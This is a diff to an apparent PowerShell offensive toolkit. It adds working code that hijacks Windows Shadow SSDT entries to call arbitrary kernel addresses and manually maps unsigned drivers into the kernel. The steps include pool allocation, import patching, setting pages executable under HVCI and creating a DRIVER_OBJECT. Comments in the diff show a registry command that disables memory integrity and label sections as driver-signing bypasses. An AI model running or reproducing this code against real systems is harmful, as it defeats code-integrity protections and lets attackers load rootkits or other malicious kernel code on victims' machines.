@@ -238,7 +238,7 @@ Get-CreateThreadCallbacks # -Slot 0 -Erase
 Get-CreateProcessCallback # -Slot 6 -Erase
 #>
 
-# gCiOptions
+# Driver bypass -> gCiOptions
 <#
 $g_CiOptions = Get-gCiOptionsAddress #-g_CiOptions 0x00000001C00391B0
 if ($g_CiOptions -ne $null) {
@@ -247,7 +247,7 @@ if ($g_CiOptions -ne $null) {
 }
 #>
 
-# SeValidateImageHeaderHook
+# Driver bypass -> SeValidateImageHeaderHook
 <#
 Clear-Host
 Write-Host
@@ -257,6 +257,22 @@ Write-Host
 
 Invoke-SeValidateImageHeaderHook -Remove
 Write-Host
+#>
+
+# Driver bypass -> Manual Map
+<#
+How to disable hvci under windows 11 > Apply & Reboot
+https://learn.microsoft.com/en-us/windows/security/hardware-security/enable-virtualization-based-protection-of-code-integrity?tabs=security
+& reg add "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity" /v "Enabled" /t REG_DWORD /d 0 /f
+
+Invoke-Driver -DriverPath 'D:\Working Project\Scripts\AdvCare.sys' -DeviceName 'AdvCare' -DriverName 'Device'
+----------------------------------
+DriverObject : -140169415395488
+ImageBase    : -140169463234560
+ImageSize    : 32768
+EntryPoint   : -140169463230160
+NtStatus     : 0
+Handle       : 6028
 #>
 
 # NT Build Number
@@ -6000,6 +6016,854 @@ function Invoke-SeValidateImageHeaderHook {
         }
     }
 }
+Function Invoke-KernelVA {
+    param (
+        [Parameter(Mandatory = $true)]
+        [Int64]$TargetVA,
+        [object[]]$Values = $null,
+        [ValidateSet("Int8", "Int32", "Int64")]
+        [string]$ReturnMode = "Int64",
+        [string]$Hook = "NtUserBuildHwndList"
+    )
+
+    # ntuser.h
+    # https://github.com/DynamoRIO/drmemory/blob/master/wininc/ntuser.h
+
+    $ParamCount = if ($Values -eq $null) { 0 } else { $Values.Length }
+    switch ($ParamCount) {
+        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  # almost never queried
+        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   # legacy GDI, rare
+        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  # legacy clipboard
+        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  # rarely hit
+        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  # rarely direct-called
+        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  # almost dead API
+        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  # legacy GDI
+        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  # keep, quiet enough
+        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  # rarely direct syscall
+        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  # rare direct call
+        10 { $Hook = "NtGdiArcInternal"                }  # 10 params # legacy GDI arc
+        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params # essentially dead
+        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params # nobody calls NtGdi directly
+    }
+
+    # Shadow SSDT Hijacking - Call arbitrary kernel VA via Shadow SSDT callback
+    # Forked from Invoke-SsdtShadowCallHijack to accept raw VA instead of function name
+
+    $TargetAddress = [IntPtr]$TargetVA
+    $AddressBytes  = [System.BitConverter]::GetBytes([Int64]$TargetVA)
+
+    $osBuild = [Marshal]::ReadInt32(0x7FFE0000, 0x260)
+    $osBuild = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion").CurrentBuild
+    if ($osBuild -ge 22000) {
+        try {
+            Resolve-SymbolFromPdb -BinaryPath C:\Windows\System32\win32kbase.sys -FunctionName guard_check_icall | Out-Null
+        } catch {
+            throw "guard_check_icall not found, cant find any hope"
+        }
+    }
+
+    $Data    = Resolve-SymbolFromFile -DllName win32u.dll -FunctionName $Hook | select -ExpandProperty Bytes
+    $SysCall = [System.BitConverter]::ToInt32($Data, 4)
+
+    $KerBase = Get-KernelBaseAddress
+    $RVA     = Resolve-SymbolFromPdb -FunctionName KeServiceDescriptorTableShadow
+    $TableAddress = [IntPtr]::Add($KerBase, $RVA)
+
+    # Extract the Index and the Selector
+    $Selector  = ($SysCall -shr 12) -band 0xF # The '1'    in 0x1021
+    $Index     = $SysCall -band 0xFFF         # The '0x21' in 0x1021
+
+    # Descriptor 0 = System Service Table (ntoskrnl)
+    # Descriptor 1 = Shadow Table (win32k)
+    # Each descriptor is 0x20 bytes (0n32 decimal)
+    $DescriptorBase = $TableAddress.ToInt64() + ($Selector * 0x20)
+
+    # Extract the Rest ..
+    $ShadowTableBase = Read-VirtualAddress -VA $DescriptorBase -AsLong
+    $EntryAddress = $ShadowTableBase + ($Index * 4)
+    $EncodedEntry = Read-VirtualAddress -VA $EntryAddress -AsInt
+
+    if ($osBuild -ge 22000) {
+        $wBase   = Resolve-DriverAddress -DriverName win32kbase.sys
+        $RtRVA   = Resolve-SymbolFromPdb -BinaryPath C:\Windows\System32\win32kbase.sys -FunctionName guard_check_icall
+        $Address = [IntPtr]::Add($wBase, $RtRVA)
+    } else {
+        $RVA      = Resolve-SymbolFromFile -DllName win32k.sys -FunctionName __win32kstub_NtUserGetClipCursor | select -ExpandProperty RVA
+        $Win32    = Resolve-DriverAddress  -DriverName win32k.sys
+        $Address  = [IntPtr]::Add($Win32, $RVA)
+    }
+
+    $TotalParams     = if ($null -ne $Values ) { $Values.Count    } else { 0 }
+    $StackParams     = if ($TotalParams -gt 4) { $TotalParams - 4 } else { 0 }
+    try {
+        $NewEncodedEntry = [int32]((($Address - $ShadowTableBase) -shl 4) -bor $StackParams)
+    } catch {
+        Write-Error "Shadow space exhausted. Reboot to reshuffle KASLR."
+        return
+    }
+
+    if ($osBuild -ge 22000) {
+
+        $Index    = -1
+        $Pattern  = @(0x48, 0x8B, 0x05)
+        $Data     = Read-VirtualAddress -VA $Address -BlockSize 0x28
+
+        for ($i = 0; $i -le ($Data.Length - 4); $i++) {
+            if ($Data[$i] -eq 0x48 -and $Data[$i+1] -eq 0x8B -and $Data[$i+2] -eq 0x05) {
+                $Index = $i
+                break
+            }
+        }
+
+        if ($Index -ne -1) {
+            # The 4-byte displacement immediately follows the 3-byte opcode
+            $DispIndex = $Index + 3
+            $Displacement = [System.BitConverter]::ToInt32($Data, $DispIndex)
+
+            # The instruction length for mov rax, [rip+disp32] is 7 bytes (3 opcode + 4 disp)
+            # RIP points to the instruction *after* this one
+            $InstructionLength = 7
+            $NextInstructionVA = [IntPtr]::Add($Address, $Index + $InstructionLength)
+            $TargetPointerVA   = [IntPtr]::Add($NextInstructionVA, $Displacement)
+        } else {
+            throw "Could not found Address"
+        }
+
+        # --- VA path: use $TargetAddress directly (no PDB resolution) ---
+
+        $OrigionalValue = 0L
+        $BindObj = Bind-KernelAddress -VA $TargetPointerVA
+        if ($BindObj -ne $null) {
+            $TmpAddr = [IntPtr]::Add($BindObj.BaseVA, $BindObj.ByteOffset)
+            $OrigionalValue = [marshal]::ReadInt64($TmpAddr)
+            [marshal]::Copy($AddressBytes, 0, $TmpAddr, 8)
+            Bind-KernelAddress -Package $BindObj -Release
+        }
+
+        $State = Get-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3"
+        if ($State.RecoverFlag) {
+            $OrigionalValue = [Int64]::Parse($State.Value)
+            Write-Warning "OrigionalValue ($OrigionalValue) Recovered After ISE Crash"
+        }
+        Set-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3" -Value $OrigionalValue -Status "Pending"
+
+    } else {
+
+        # --- VA path: use $TargetAddress directly (no PDB resolution) ---
+        $InstructionPrefix = [Byte[]] @(0x48, 0xB8)
+        $InstructionEnd    = [Byte[]] @(0xFF, 0xE0)
+        $FinalInstruction  = $InstructionPrefix + $AddressBytes + $InstructionEnd
+
+        $backupArray = New-Object byte[] 16
+        $AddrBytes2 = [System.BitConverter]::GetBytes([int64]$Address)
+        $UnsignedAddress = [System.BitConverter]::ToUInt64($AddrBytes2, 0)
+        $ProcID = (Get-Process -Name explorer).Id
+
+        $AddressPa = Resolve-DirectoryTable -VA $UnsignedAddress -ProcessID $ProcID
+        if ($AddressPa -eq $null -or $AddressPa -eq 0) {
+            throw "Fail to Get PA Address"
+        }
+
+        $va = Map-VirtualAddress -PA $AddressPa -BlockSize 16 -DriverName ktapi
+        if ($null -ne $va -and $va -ne 0L) {
+            $Address = try { [IntPtr]$va } catch { [IntPtr]$va.MappedAddress }
+            [Marshal]::Copy($Address, $BackupArray, 0, $BackupArray.Length)
+            [marshal]::Copy($FinalInstruction, 0, $Address, $FinalInstruction.Length)
+
+            Unmap-VirtualAddress -MappedAddress $va -DriverName ktapi | Out-Null
+        } else {
+            $backupArray = $null
+        }
+    }
+
+    $MapObj = Map-KernelMemory -VA $EntryAddress -Size 4 -Mode gibepext -CacheType MmCached
+    if ($MapObj -and $MapObj.MappedAddress -ne 0) {
+        Write-VirtualAddress -VA $MapObj.MappedAddress -Int $NewEncodedEntry | Out-Null
+        Free-IntPtr -handle $MapObj.Device -Method NtHandle
+    }
+
+    try {
+        if ($ReturnMode -eq "Int64") {
+            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return int64
+        } elseif ($ReturnMode -eq "Int32") {
+            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return int32
+        } else {
+            $Res = Invoke-UnmanagedMethod -Dll win32u -Function $Hook -Values $values -Return byte
+        }
+        return $Res
+    }
+    finally {
+        $MapObj = Map-KernelMemory -VA $EntryAddress -Size 4 -Mode gibepext -CacheType MmCached
+        if ($MapObj -and $MapObj.MappedAddress -ne 0) {
+            Write-VirtualAddress -VA $MapObj.MappedAddress -Int $EncodedEntry | Out-Null
+            Free-IntPtr -handle $MapObj.Device -Method NtHandle
+        }
+
+        if ($osBuild -ge 22000) {
+            $BindObj = Bind-KernelAddress -VA $TargetPointerVA
+            if ($BindObj -ne $null) {
+                $TmpAddr = [IntPtr]::Add($BindObj.BaseVA, $BindObj.ByteOffset)
+                [marshal]::WriteInt64($TmpAddr, $OrigionalValue)
+                Bind-KernelAddress -Package $BindObj -Release
+                Set-RecoveryState -RegPath "HKCU:\Software\StateRecoveryManager3" -Status Succeed
+            }
+        } elseif ($backupArray) {
+            $va = Map-VirtualAddress -PA $AddressPa -BlockSize 16 -DriverName ktapi
+            if ($null -ne $va -and $va -ne 0L) {
+                $Address = try { [IntPtr]$va } catch { [IntPtr]$va.MappedAddress }
+                [marshal]::Copy($backupArray, 0, $Address, $backupArray.Length)
+                Unmap-VirtualAddress -MappedAddress $va -DriverName ktapi | Out-Null
+            }
+        }
+    }
+}
+function Invoke-Driver {
+<#
+.SYNOPSIS
+    Maps an unsigned driver into kernel via PPLcontrol primitives (V3 method).
+
+.DESCRIPTION
+    Optimized for minimal kernel round-trips with full crash logging.
+
+    PHASE 1  Parse PE + build mapped image locally       (0 kernel calls)
+    PHASE 2  ExAllocatePoolWithTag                       (1 SSDT)
+    PHASE 3  Apply relocations on local buffer           (0 kernel calls)
+    PHASE 4  Resolve imports + patch IAT locally         (N SSDT, 1 per import)
+    PHASE 5  Write image to kernel in 4K pages           (ceil(ImageSize/4K) Writes)
+    PHASE 6  Create DRIVER_OBJECT + init as byte[]       (3 SSDT + 1 Read + 1 Write)
+    PHASE 7  Call DriverEntry                            (1 SSDT)
+
+    Total:   7 + N + ceil(ImageSize/0x1000) kernel calls
+
+    Logs every step to screen (Write-Host) and to a file on the Desktop.
+    If anything crashes/throws, the log shows exactly which phase and
+    what values were in play at the time.
+
+.PARAMETER DriverPath
+    Path to the .sys file to map.
+
+.PARAMETER LogPath
+    Log file path. Default: Desktop\MapDriver.log
+#>
+    [CmdletBinding()]
+    param (
+        [Parameter(Mandatory = $true)]
+        [string]$DriverPath,
+
+        [string]$DriverName = "MappedDriver",
+        [string]$RegistryPath = "\Registry\Machine\System\CurrentControlSet\Services\Fake",
+
+        [string]$DeviceName,                # e.g. "AdvCare” opens handle after mapping
+        [string]$DevicePrefix = '??',       # namespace prefix: '??' (default) or 'Device'
+
+        [int]$ChunkSize = 0x400,   # shield.sys packet is 0x450, data at 0x50 max 0x400 (1KB)
+
+        [string]$LogPath = (Join-Path ([Environment]::GetFolderPath('Desktop')) 'MapDriver.log')
+    )
+
+    $osBuild = [int](Get-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion" -ErrorAction Stop).CurrentBuild
+    if ($osBuild -ge 22000) {
+        $hypervisorActive = [bool](Get-CimInstance -ClassName Win32_ComputerSystem -ErrorAction Stop).HypervisorPresent
+        $dg = Get-CimInstance -ClassName Win32_DeviceGuard -Namespace root\Microsoft\Windows\DeviceGuard -ErrorAction Stop
+        $hvciActive = (@($dg.SecurityServicesRunning) -contains 2)
+        if ($hypervisorActive -and $hvciActive) {
+            throw "Hypervisor / HVCI is active (HypervisorPresent=$hypervisorActive, HVCIActive=$hvciActive). Disable Memory integrity and reboot."
+        }
+    }
+
+    $Marshal = [System.Runtime.InteropServices.Marshal]
+
+    # ================================================================
+    #  Logging helper -- writes to screen AND appends to log file
+    # ================================================================
+
+    $Script:LogFile = $LogPath
+
+    function Log {
+        param([string]$Msg, [string]$Level = 'INFO')
+        $ts   = Get-Date -Format 'yyyy-MM-dd HH:mm:ss.fff'
+        $line = "[{0}] [{1}] {2}" -f $ts, $Level, $Msg
+        switch ($Level) {
+            'ERROR' { Write-Host $line -ForegroundColor Red }
+            'WARN'  { Write-Host $line -ForegroundColor Yellow }
+            'OK'    { Write-Host $line -ForegroundColor Green }
+            default { Write-Host $line -ForegroundColor Cyan }
+        }
+        [System.IO.File]::AppendAllText($Script:LogFile, "$line`r`n", [System.Text.UTF8Encoding]::new($false))
+    }
+
+    # ================================================================
+    #  Chunked kernel writer
+    # ================================================================
+
+    function Write-KernelChunked {
+        param (
+            [Int64]$BaseVA,
+            [byte[]]$Data,
+            [int]$PageSize
+        )
+        $Offset = 0
+        $Total  = $Data.Length
+        while ($Offset -lt $Total) {
+            $Len   = [Math]::Min($PageSize, $Total - $Offset)
+            $Chunk = New-Object byte[] $Len
+            [Array]::Copy($Data, $Offset, $Chunk, 0, $Len)
+            Write-VirtualAddress -VA ([IntPtr]($BaseVA + $Offset)) -Value $Chunk
+            $Offset += $Len
+        }
+    }
+
+    # ================================================================
+    #  Start
+    # ================================================================
+
+    Log "============================================"
+    Log "Invoke-MapDriver starting"
+    Log ("  Driver   : {0}" -f $DriverPath)
+    Log ("  Name     : \Driver\{0}" -f $DriverName)
+    Log ("  Registry : {0}" -f $RegistryPath)
+    Log ("  ChunkSize: 0x{0:X}" -f $ChunkSize)
+    Log ("  Log file : {0}" -f $LogPath)
+    Log "============================================"
+
+    if (-not (Test-Path $DriverPath)) {
+        Log "Driver file not found: $DriverPath" 'ERROR'
+        throw "File not found: $DriverPath"
+    }
+
+    $RawBytes = [System.IO.File]::ReadAllBytes($DriverPath)
+    $Pin = [System.Runtime.InteropServices.GCHandle]::Alloc($RawBytes, 'Pinned')
+    $RawBase = $Pin.AddrOfPinnedObject()
+
+    # Track state for crash diagnostics
+    $State = [ordered]@{
+        Phase        = 'INIT'
+        PoolBase     = 0
+        DrvObjVA     = 0
+        ImageSize    = 0
+        EntryVA      = 0
+        LastImport   = ''
+        RelocCount   = 0
+        ImportCount  = 0
+        ChunksWritten = 0
+    }
+
+    try {
+        # ==============================================================
+        # PHASE 1 -- Parse PE + build full mapped image (0 kernel calls)
+        # ==============================================================
+
+        $State.Phase = 'PHASE1_PARSE_PE'
+        Log "PHASE 1: Parsing PE headers..."
+
+        $DOS = $Marshal::PtrToStructure($RawBase, [Type][PE+_IMAGE_DOS_HEADER])
+
+        if ($DOS.e_magic -ne 0x5A4D) {
+            Log ("Invalid DOS magic: 0x{0:X} (expected 0x5A4D)" -f $DOS.e_magic) 'ERROR'
+            throw "Not a valid PE file"
+        }
+
+        $NT = $Marshal::PtrToStructure(
+            [IntPtr]($RawBase.ToInt64() + $DOS.e_lfanew),
+            [Type][PE+_IMAGE_NT_HEADERS64]
+        )
+
+        if ($NT.Signature -ne 0x4550) {
+            Log ("Invalid PE signature: 0x{0:X}" -f $NT.Signature) 'ERROR'
+            throw "Invalid PE signature"
+        }
+
+        if ($NT.FileHeader.Machine -ne 0x8664) {
+            Log ("Not x64: Machine=0x{0:X}" -f $NT.FileHeader.Machine) 'ERROR'
+            throw "Only x64 drivers supported"
+        }
+
+        # Cast all PE fields to [Int64] PE headers use UInt32/UInt64 which
+        # cause PowerShell to promote arithmetic to Double, breaking :X format
+        $ImageSize   = [Int64]$NT.OptionalHeader.SizeOfImage
+        $HeaderSize  = [Int64]$NT.OptionalHeader.SizeOfHeaders
+        $EntryRVA    = [Int64]$NT.OptionalHeader.AddressOfEntryPoint
+        $OrigBase    = [Int64]$NT.OptionalHeader.ImageBase
+        $NumSections = [Int32]$NT.FileHeader.NumberOfSections
+        $KernelBase  = [Int64](Get-KernelBaseAddress)
+
+        $State.ImageSize = $ImageSize
+
+        Log ("  ImageSize    = 0x{0:X} ({1} KB)" -f $ImageSize, [Math]::Round($ImageSize/1024))
+        Log ("  EntryRVA     = 0x{0:X}" -f $EntryRVA)
+        Log ("  ImageBase    = 0x{0:X}" -f $OrigBase)
+        Log ("  Sections     = {0}" -f $NumSections)
+        Log ("  KernelBase   = 0x{0:X}" -f $KernelBase)
+
+        # Build local mapped image
+        $Image = New-Object byte[] $ImageSize
+        $Marshal::Copy($RawBase, $Image, 0, $HeaderSize)
+
+        $SecPtr  = [IntPtr]($RawBase.ToInt64() + $DOS.e_lfanew + $Marshal::SizeOf([Type][PE+_IMAGE_NT_HEADERS64]))
+        $SecSize = $Marshal::SizeOf([Type][PE+_IMAGE_SECTION_HEADER])
+
+        for ($s = 0; $s -lt $NumSections; $s++) {
+            $Sec = $Marshal::PtrToStructure(
+                [IntPtr]($SecPtr.ToInt64() + ($s * $SecSize)),
+                [Type][PE+_IMAGE_SECTION_HEADER]
+            )
+            if ($Sec.SizeOfRawData -eq 0) {
+                Log ("  Section {0}: empty (VirtSize=0x{1:X}), skipped" -f $s, $Sec.VirtualSize)
+                continue
+            }
+            $Len = [Math]::Min($Sec.SizeOfRawData, $Sec.VirtualSize)
+            $Marshal::Copy(
+                [IntPtr]($RawBase.ToInt64() + $Sec.PointerToRawData),
+                $Image, $Sec.VirtualAddress, $Len
+            )
+            Log ("  Section {0}: VA=0x{1:X} Raw=0x{2:X} Size=0x{3:X}" -f $s, $Sec.VirtualAddress, $Sec.PointerToRawData, $Len)
+        }
+
+        Log "PHASE 1 complete" 'OK'
+
+        # ==============================================================
+        # PHASE 2 -- Allocate kernel pool (1 SSDT call)
+        # ==============================================================
+
+        $State.Phase = 'PHASE2_POOL_ALLOC'
+        $osBuild = [int](Get-CimInstance Win32_OperatingSystem).BuildNumber
+        Log "PHASE 2: Allocating kernel pool (Build $osBuild)..."
+
+        if ($osBuild -ge 22000) {
+            # Win11/HVCI: MmAllocateIndependentPages allocates from PFN database
+            # Pages start WRITABLE. After image write, we flip to EXECUTABLE
+            # via MmSetPageProtection (Phase 5.5). Both are unexported PDB resolve.
+            $AllocRVA = Resolve-SymbolFromPdb -FunctionName MmAllocateIndependentPages
+            $AllocVA  = [Int64]($KernelBase + $AllocRVA)
+            Log ("  MmAllocateIndependentPages at 0x{0:X}" -f $AllocVA)
+
+            # MmAllocateIndependentPages(SIZE_T NumberOfBytes, ULONG Node)
+            $PoolBase = Invoke-SsdtNtCallHijack `
+                -Function MmAllocateIndependentPages `
+                -Values @([Int64]$ImageSize, 0L) `
+                -ResolveMode PDB -ReturnMode Int64
+            Log ("  Used MmAllocateIndependentPages (PFN direct, writable)") 'OK'
+        } else {
+            # Win10: NonPagedPool (0) is already RWX, no HVCI
+            $PoolBase = Invoke-SsdtNtCallHijack `
+                -Function ExAllocatePoolWithTag `
+                -Values @(0L, [Int64]$ImageSize, [Int64]0x4472764D)
+        }
+
+        if ($PoolBase -eq $null -or $PoolBase -eq 0) {
+            Log "Pool allocation returned NULL!" 'ERROR'
+            throw "Pool allocation returned NULL (shadow space exhausted? reboot & retry)"
+        }
+
+        $ExecBase = $PoolBase
+
+        $State.PoolBase = $PoolBase
+        Log ("  Pool at 0x{0:X}" -f $PoolBase) 'OK'
+
+        # ==============================================================
+        # PHASE 3 -- Relocations on local buffer (0 kernel calls)
+        # ==============================================================
+
+        $State.Phase = 'PHASE3_RELOCATIONS'
+        $Delta = [Int64]($PoolBase - $OrigBase)
+        Log ("PHASE 3: Relocations (delta=0x{0:X})..." -f $Delta)
+
+        $RelocCount = 0
+        if ($Delta -ne 0) {
+            $RD = $NT.OptionalHeader.DataDirectory[5]
+            if ($RD.VirtualAddress -ne 0 -and $RD.Size -ne 0) {
+                Log ("  Reloc dir at RVA 0x{0:X}, size 0x{1:X}" -f [Int64]$RD.VirtualAddress, [Int64]$RD.Size)
+                $Pos = $RD.VirtualAddress
+                $End = $Pos + $RD.Size
+
+                while ($Pos -lt $End) {
+                    $BlockRVA  = [Int32][BitConverter]::ToUInt32($Image, $Pos)
+                    $BlockSize = [Int32][BitConverter]::ToUInt32($Image, $Pos + 4)
+                    if ($BlockSize -eq 0) { break }
+
+                    $Count = ($BlockSize - 8) / 2
+                    for ($e = 0; $e -lt $Count; $e++) {
+                        $Entry = [BitConverter]::ToUInt16($Image, $Pos + 8 + $e * 2)
+                        if (($Entry -shr 12) -eq 10) {
+                            $Fix = $BlockRVA + ($Entry -band 0xFFF)
+                            $Old = [BitConverter]::ToInt64($Image, $Fix)
+                            [Array]::Copy(
+                                [BitConverter]::GetBytes([Int64]($Old + $Delta)),
+                                0, $Image, $Fix, 8
+                            )
+                            $RelocCount++
+                        }
+                    }
+                    $Pos += $BlockSize
+                }
+            }
+        }
+        $State.RelocCount = $RelocCount
+        Log ("  Applied {0} relocations" -f $RelocCount) 'OK'
+
+        # ==============================================================
+        # PHASE 4 -- Resolve imports + patch IAT locally
+        # ==============================================================
+
+        $State.Phase = 'PHASE4_IMPORTS'
+        Log "PHASE 4: Resolving imports..."
+
+        $ImportCount = 0
+        $UnresolvedCount = 0
+        $ID = $NT.OptionalHeader.DataDirectory[1]
+
+        if ($ID.VirtualAddress -ne 0) {
+            $DPos = $ID.VirtualAddress
+
+            while ($true) {
+                $OFT  = [Int32][BitConverter]::ToUInt32($Image, $DPos + 0)
+                $NRVA = [Int32][BitConverter]::ToUInt32($Image, $DPos + 12)
+                $FT   = [Int32][BitConverter]::ToUInt32($Image, $DPos + 16)
+                if ($NRVA -eq 0) { break }
+
+                $NEnd = [Array]::IndexOf($Image, [byte]0, $NRVA)
+                $Dll  = [System.Text.Encoding]::ASCII.GetString($Image, $NRVA, $NEnd - $NRVA)
+                Log ("  DLL: {0}" -f $Dll)
+
+                $Thunk = if ($OFT -ne 0) { $OFT } else { $FT }
+                $Idx = 0
+
+                while ($true) {
+                    $TV = [BitConverter]::ToInt64($Image, $Thunk + $Idx * 8)
+                    if ($TV -eq 0) { break }
+
+                    if (($TV -band ([Int64]::MinValue)) -eq 0) {
+                        $HintOfs = [Int32]($TV -band 0x7FFFFFFF)
+                        $FnEnd   = [Array]::IndexOf($Image, [byte]0, $HintOfs + 2)
+                        $FnName  = [System.Text.Encoding]::ASCII.GetString(
+                            $Image, $HintOfs + 2, $FnEnd - $HintOfs - 2
+                        )
+
+                        $State.LastImport = "{0}!{1}" -f $Dll, $FnName
+
+                        # Resolve from PE export table locally (no SSDT call needed)
+                        $Addr = 0
+                        try {
+                            $SymResult = Resolve-SymbolFromFile `
+                                -DllName $Dll -FunctionName $FnName -ErrorAction SilentlyContinue
+                            if ($SymResult -and $SymResult.RVA) {
+                                $Addr = [Int64]($KernelBase + [Int64]$SymResult.RVA)
+                            }
+                        } catch {
+                            Log ("    Export lookup failed for {0}!{1}, trying SSDT..." -f $Dll, $FnName) 'WARN'
+                        }
+
+                        # Fallback to MmGetSystemRoutineAddress via SSDT
+                        if ($Addr -eq 0) {
+                            $UPtr = Init-NativeString -Value $FnName -Encoding Unicode
+                            try {
+                                $Addr = Invoke-SsdtNtCallHijack `
+                                    -Function MmGetSystemRoutineAddress `
+                                    -Values @($UPtr, 0L)
+                            } catch {
+                                Log ("    SSDT fallback failed for {0}!{1}: {2}" -f $Dll, $FnName, $_.Exception.Message) 'ERROR'
+                                $Addr = 0
+                            } finally {
+                                Free-NativeString -StringPtr $UPtr
+                            }
+                        }
+
+                        if ($Addr -ne 0) {
+                            [Array]::Copy(
+                                [BitConverter]::GetBytes([Int64]$Addr),
+                                0, $Image, $FT + $Idx * 8, 8
+                            )
+                            Log ("    {0} = 0x{1:X}" -f $FnName, $Addr)
+                            $ImportCount++
+                        } else {
+                            Log ("    UNRESOLVED: {0}!{1}" -f $Dll, $FnName) 'WARN'
+                            $UnresolvedCount++
+                        }
+                    }
+                    $Idx++
+                }
+                $DPos += 20
+            }
+        }
+
+        $State.ImportCount = $ImportCount
+        Log ("  Resolved {0} imports, {1} unresolved" -f $ImportCount, $UnresolvedCount) $(if ($UnresolvedCount -gt 0) {'WARN'} else {'OK'})
+
+        # ==============================================================
+        # PHASE 5 -- Write image to kernel in chunks
+        # ==============================================================
+
+        $State.Phase = 'PHASE5_WRITE_IMAGE'
+        $TotalChunks = [Math]::Ceiling($ImageSize / $ChunkSize)
+        Log ("PHASE 5: Writing 0x{0:X} bytes in {1} chunks..." -f $ImageSize, $TotalChunks)
+
+        $Offset = 0
+        $ChunkNum = 0
+        while ($Offset -lt $ImageSize) {
+            $Len   = [Math]::Min($ChunkSize, $ImageSize - $Offset)
+            $Chunk = New-Object byte[] $Len
+            [Array]::Copy($Image, $Offset, $Chunk, 0, $Len)
+
+            try {
+                Write-VirtualAddress -VA ([IntPtr]($PoolBase + $Offset)) -Value $Chunk | Out-Null
+            } catch {
+                Log ("  CRASH writing chunk {0}/{1} at offset 0x{2:X} (VA 0x{3:X}, Len=0x{4:X}): {5}" -f `
+                    $ChunkNum, $TotalChunks, $Offset, [Int64]($PoolBase + $Offset), $Len, $_.Exception.Message) 'ERROR'
+                throw
+            }
+
+            $ChunkNum++
+            $State.ChunksWritten = $ChunkNum
+            Log ("  Chunk {0}/{1} OK (0x{2:X} bytes at offset 0x{3:X})" -f $ChunkNum, $TotalChunks, $Len, $Offset)
+            $Offset += $Len
+        }
+
+        $State.ChunksWritten = $ChunkNum
+        Log ("  {0} chunks written" -f $ChunkNum) 'OK'
+
+        # ==============================================================
+        # PHASE 5.5 -- Flip pages to executable (Win11/HVCI only)
+        # MmSetPageProtection talks to the hypervisor’ EPT gets X bit
+        # ==============================================================
+
+        if ($osBuild -ge 22000) {
+            $State.Phase = 'PHASE5_5_SET_PROTECTION'
+            Log "PHASE 5.5: MmSetPageProtection’ PAGE_EXECUTE_READWRITE..."
+
+            $ProtRVA = Resolve-SymbolFromPdb -FunctionName MmSetPageProtection
+            $ProtVA  = [Int64]($KernelBase + $ProtRVA)
+            Log ("  MmSetPageProtection at 0x{0:X}" -f $ProtVA)
+
+            # MmSetPageProtection(PVOID VA, SIZE_T Size, ULONG NewProtect)
+            # PAGE_EXECUTE_READWRITE = 0x40
+            $ProtResult = Invoke-SsdtNtCallHijack `
+                -Function MmSetPageProtection `
+                -Values @($PoolBase, [Int64]$ImageSize, [Int64]0x40) `
+                -ReturnMode Int64 -ResolveMode PDB
+            Log ("  MmSetPageProtection returned: {0}" -f $ProtResult) $(if ($ProtResult -ne 0) {'OK'} else {'WARN'})
+        }
+
+        # ==============================================================
+        # PHASE 6 -- Create DRIVER_OBJECT
+        # ==============================================================
+
+        $State.Phase = 'PHASE6_DRIVER_OBJECT'
+        Log "PHASE 6: Creating DRIVER_OBJECT..."
+
+        $DrvObjSize = 0x1A0
+
+        # 6a: IoDriverObjectType
+        $State.Phase = 'PHASE6a_IoDriverObjectType'
+        $TypeRVA = [Int64](Resolve-SymbolFromFile `
+            -DllName ntoskrnl.exe -FunctionName IoDriverObjectType |
+            Select-Object -ExpandProperty RVA)
+        $TypeVA  = [Int64]($KernelBase + $TypeRVA)
+        $TypePtr = [Int64](Read-VirtualAddress -VA ([IntPtr]$TypeVA) -AsLong)
+        Log ("  IoDriverObjectType at 0x{0:X} -> 0x{1:X}" -f $TypeVA, $TypePtr)
+
+        # 6b: ObCreateObject
+        $State.Phase = 'PHASE6b_ObCreateObject'
+        $NamePtr    = Init-NativeString -Value "\Driver\${DriverName}" -Encoding Unicode
+        $ObjAttrPtr = New-IntPtr -Size 48
+        $OutPtr     = New-IntPtr -Size 8
+
+        $Marshal::WriteInt32($ObjAttrPtr, 0,  48)
+        $Marshal::WriteInt64($ObjAttrPtr, 8,  0)
+        $Marshal::WriteInt64($ObjAttrPtr, 16, $NamePtr.ToInt64())
+        $Marshal::WriteInt32($ObjAttrPtr, 24, 0x42)
+        $Marshal::WriteInt64($ObjAttrPtr, 32, 0)
+        $Marshal::WriteInt64($ObjAttrPtr, 40, 0)
+
+        Log ("  Calling ObCreateObject (TypeObj=0x{0:X}, Size=0x{1:X})..." -f $TypePtr, $DrvObjSize)
+
+        $St = Invoke-SsdtNtCallHijack -Function ObCreateObject -Values @(
+            0L, $TypePtr, $ObjAttrPtr.ToInt64(), 0L, 0L,
+            [Int64]$DrvObjSize, 0L, 0L, $OutPtr.ToInt64()
+        )
+        $DrvObjVA = $Marshal::ReadInt64($OutPtr)
+
+        if ($DrvObjVA -eq 0) {
+            Log ("ObCreateObject FAILED: NTSTATUS=0x{0:X}" -f $St) 'ERROR'
+            throw ("ObCreateObject failed: 0x{0:X}" -f $St)
+        }
+
+        $State.DrvObjVA = $DrvObjVA
